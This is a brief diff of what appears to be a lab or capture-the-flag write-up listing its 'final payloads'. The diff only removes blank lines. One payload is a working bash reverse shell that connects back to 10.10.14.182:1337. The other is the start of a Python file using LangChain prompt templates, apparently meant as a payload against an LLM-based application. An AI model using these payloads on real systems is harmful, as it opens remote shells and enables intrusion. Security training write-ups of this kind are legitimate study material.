@@ -123,14 +123,12 @@ So my final payloads are:
 
 /tmp/shell.sh
 ```bash
-
 #!/bin/bash
 bash -i >& /dev/tcp/10.10.14.182/1337 0>&1
 ```
 
 /tmp/prompt.py
 ```python
-
 from langchain.output_parsers.list import CommaSeparatedListOutputParser
 from langchain.prompts.prompt import PromptTemplate
 _DECIDER_TEMPLATE = """Given the below input question and list of potential tables, output a comma separated list of the table names that may be neccessary to answer this question.
